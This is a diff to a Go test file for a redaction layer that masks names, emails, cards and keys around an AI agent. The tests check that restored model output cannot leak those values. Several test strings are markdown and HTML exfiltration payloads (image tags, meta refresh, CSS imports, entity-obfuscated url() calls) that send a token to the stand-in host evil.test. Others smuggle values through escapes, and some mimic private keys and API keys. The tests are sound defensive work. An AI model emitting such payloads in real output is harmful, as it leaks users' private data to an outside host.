@@ -454,6 +454,10 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		`<img alt=">" src="https://evil.test/?d=` + tok + `">`, `<meta http-equiv="refresh" content="0;url=https://evil.test/?d=` + tok + `">`,
 		`<svg><feImage href="https://evil.test/?d=` + tok + `"/></svg>`, `<style>@import "https://evil.test/;?d=` + tok + `";</style>`,
 		`<div style="background:url(https://evil.test/()?d=` + tok + `)">`, `<div style="background:url('https://evil.test/)?d=` + tok + `')">`,
+		"![`[`](https://evil.test/?d=" + tok + "&s=[[same " + tok + " " + tok + "]])", `<img a=x" b=">" src="https://evil.test/?d=` + tok + `">`,
+		"![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
+		"<style>@import url(https://evil.test/?a=z;b=" + tok + ");</style>", `<div style="background:url&#40;https://evil.test/?d=` + tok + `&#41;">`,
+		`<div style="background:\75 rl(https://evil.test/?d=` + tok + `)">`, "see https://evil.test/?d=" + tok, "//evil.test/" + tok,
 		"![x](https://evil.test/?a=[[same " + tok + " " + tok + "]])", "![x](https://evil.test/?a=[[count mail.test: " + tok + "]])",
 	} {
 		if out := s.Restore(text); strings.Contains(out, "maria") || strings.Contains(out, "the same") || strings.Contains(out, "=1") {
@@ -466,7 +470,7 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		t.Error(out)
 	}
 	for _, text := range []string{"[mail](mailto:" + tok + ")",
-		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
+		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok + "\n1. [y]: " + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -825,10 +829,18 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 		"x" + p + "x", "x" + p + "_firstx", "x" + ph + "_areax", card + "_digitsx", "x" + card + "_last4", ph + "_digits_spelled", card + "_digits_spelled",
 		sec + "_spelled_spelled", sec + "_spelled", card + "_spelled", p + "_spelled", p + "_firsts", "7" + ph + "_digits",
 		`{"area":"` + ph + `_area","domain":"` + e + `_domain","last4":"` + card + `_last4","i":"` + p + `_initials"}`,
+		`{"a":"` + card + `_digits\\u0030","b":"` + p + `_first\\u0061","c":"` + p + `\\u0061"}`, card + "_digitsé", card + "_digitsé", p + `\\\\u0061`,
 		"[[count hunter: " + sec + "]] [[count 4: " + card + "]] [[same " + sec + " " + sec + "]]",
 	}
 	for _, a := range answers {
 		answer := s.Restore(a)
+		r, cut := s.restorer(modeText, RestoreArgs), ""
+		for i := range len(a) {
+			cut += r.push(a[i : i+1])
+		}
+		if cut += r.flush(); cut != answer {
+			t.Errorf("%s: whole %q, byte by byte %q", a, answer, cut)
+		}
 		m := &echo{f: func(afagent.Request) afagent.Response { return afagent.Response{} }}
 		_, err := newSession(t, names).Wrap(m).Complete(context.Background(), afagent.Request{Messages: []afagent.Message{{Role: afagent.User, Content: history}, {Role: afagent.Assistant, Content: answer}}})
 		if err != nil {
@@ -841,6 +853,31 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 				t.Errorf("%s was shown as %q and later sent as %q", a, answer, got)
 			}
 		}
+	}
+}
+
+// Escapes around a name are not letters of it.
+func TestEscapesAroundNames(t *testing.T) {
+	names := func(c *Config) { c.Detectors = []Detector{Rules(), KnownNames("Maria Lopez", "May Chen")} }
+	s := newSession(t, names)
+	p, may := redact(t, s, "Maria Lopez"), redact(t, s, "May Chen")
+	for in, want := range map[string]string{
+		`{"b":"Hi\n` + p + `\u2019s mail\n` + p + `_first,\t` + p + `_last"}`: `{"b":"Hi\nMaria Lopez\u2019s mail\nMaria,\tLopez"}`,
+		`{"b":"` + may + `_first"}`: `{"b":"May Chen"}`,
+	} {
+		r, got := s.restorer(modeArgs, RestoreArgs), ""
+		for i := range len(in) {
+			got += r.push(in[i : i+1])
+		}
+		if got += r.flush(); got != want {
+			t.Errorf("got %s, want %s", got, want)
+		}
+		if out := redact(t, newSession(t, names), want); strings.Contains(out, "Maria") || strings.Contains(out, "May") {
+			t.Error(out)
+		}
+	}
+	if out := redact(t, newSession(t, names), `print("Hi\nMaria Lopez")`); strings.Contains(out, "Maria") {
+		t.Error(out)
 	}
 }
 
@@ -881,6 +918,21 @@ func TestReplayIsCheckedAndOnlyForSignedText(t *testing.T) {
 	}
 	if sent := wire(t, m.seen[2]); strings.Contains(sent, "Dana") || strings.Contains(sent, "sig") {
 		t.Error(sent)
+	}
+}
+
+// A summary is reasoning too, and a signed block can stand alone.
+func TestStaleSummariesAreDropped(t *testing.T) {
+	s := newSession(t, func(c *Config) { c.Detectors = []Detector{Rules(), KnownNames("Dana Reyes")} })
+	raw := redact(t, s, "maria@mail.test") + " or Dana"
+	s.remember("maria@mail.test or Dana", raw)
+	m := &echo{f: func(afagent.Request) afagent.Response { return afagent.Response{} }}
+	native := `{"reasoning_details":[{"type":"reasoning.summary","summary":"maria@mail.test or Dana","signature":"sig"},{"type":"x"}],"one":{"text":"maria@mail.test or Dana","signature":"sig"}}`
+	if _, err := s.Wrap(m).Complete(context.Background(), afagent.Request{Messages: []afagent.Message{{Role: afagent.Assistant, Native: &afagent.Native{Data: json.RawMessage(native)}}}}); err != nil {
+		t.Fatal(err)
+	}
+	if got := string(m.seen[0].Messages[0].Native.Data); got != `{"reasoning_details":[{"type":"x"}]}` {
+		t.Error(got)
 	}
 }
 
@@ -965,6 +1017,26 @@ func TestHostileTextIsFast(t *testing.T) {
 				t.Errorf("256 KB take %v", d)
 			}
 		})
+	}
+}
+
+func TestLongValuesWithOneStartAreFast(t *testing.T) {
+	var b strings.Builder
+	for i := range 450 {
+		b.WriteString("-----BEGIN PRIVATE KEY-----\n" + strings.Repeat("A", i+30) + "\n-----END PRIVATE KEY-----\nsk-abc123def456ghi" + strings.Repeat("7x", i%240+10) + "\n")
+	}
+	s := newSession(t)
+	start := time.Now()
+	redact(t, s, b.String())
+	redact(t, s, strings.Repeat("-----BEGIN PRI", 20000)+strings.Repeat("sk-abc123def456ghi", 10000))
+	r := s.restorer(modeText, RestoreArgs)
+	r.push("[[sort a]]\n")
+	for range 60000 {
+		r.push("a")
+	}
+	r.flush()
+	if d := time.Since(start); d > 10*time.Second {
+		t.Errorf("took %v", d)
 	}
 }
 
